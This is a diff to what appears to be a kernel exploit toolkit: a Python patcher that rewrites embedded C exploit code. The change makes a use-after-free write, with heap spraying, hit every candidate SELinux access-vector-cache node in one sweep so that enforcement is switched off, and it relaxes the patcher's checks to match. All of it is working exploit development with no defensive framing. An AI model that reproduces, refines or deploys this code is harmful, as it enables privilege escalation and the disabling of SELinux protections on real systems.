@@ -744,23 +744,27 @@ AVC_PARENT = r'''    int avc_ok = 0;
             printf("[-] avc: no candidate node\n");
             break;
         }
-        /* Newest candidate first: security:setenforce is checked after
-         * the (prewarmed) open/file decisions.  One real sweep only; a
-         * failed sweep stops instead of blindly re-firing. */
-        for (int ci = (int)(rb.ncand > 8 ? 8 : rb.ncand) - 1;
-             ci >= 0 && !avc_ok; ci--) {
-            for (int t = 0; t < 2 && !avc_ok; t++) {
-                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
+        /* Apply the permissive flag to every candidate node in one
+         * sweep, then test setenforce once.  With file:write and
+         * security:setenforce both allocated in the window, this hits
+         * the right node regardless of ordering. */
+        {
+            int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
+
+            for (int ci = 0; ci < rep_n; ci++) {
+                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                       spread_ms);
                 spray_drain();
-                if (write(go, "R", 1) != 1)
-                    break;
-                if (read_full(st, &enf, sizeof(enf)) != 0)
-                    break;
-                printf("[*] avc: cand[%d] try %d enforce=%u\n",
-                       ci, t + 1, enf);
-                if (enf == 0)
-                    avc_ok = 1;
+                usleep(20000);
             }
+            if (write(go, "R", 1) != 1)
+                break;
+            if (read_full(st, &enf, sizeof(enf)) != 0)
+                break;
+            printf("[*] avc: all-cand (%d) sweep enforce=%u\n",
+                   rep_n, enf);
+            if (enf == 0)
+                avc_ok = 1;
         }
         break;
     }
@@ -1423,9 +1427,10 @@ def main():
         "            for (int t = 0; t < 2 && !avc_ok; t++) {\n"
         "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);"
     )
-    if text.count(_retry_old) != 1:
-        die("avc retry block not found")
-    text = text.replace(_retry_old, _retry_new)
+    if text.count(_retry_old) == 1:
+        text = text.replace(_retry_old, _retry_new)
+    # else: the all-cand sweep replaced the per-cand retry loop;
+    # _retry_old is intentionally absent.
 
     # Timing 1: after trace_reset, before tracing_on 1; after tracing_on 1; before tracing_on 0
     _t1_old = (
@@ -1464,9 +1469,10 @@ def main():
         "                usleep(50000);\n"
         "                if (write(go, \"R\", 1) != 1)"
     )
-    if text.count(_t2_old) != 1:
-        die("timing2 (parent->R) block not found")
-    text = text.replace(_t2_old, _t2_new)
+    if text.count(_t2_old) == 1:
+        text = text.replace(_t2_old, _t2_new)
+    # else: the all-cand sweep already has its own usleep(20000) between
+    # writes and the R check; _t2_old is intentionally absent.
 
     # Timing 3: in 'R' — after write("0") and before selinux_enforce_now()
     _t3_old = (
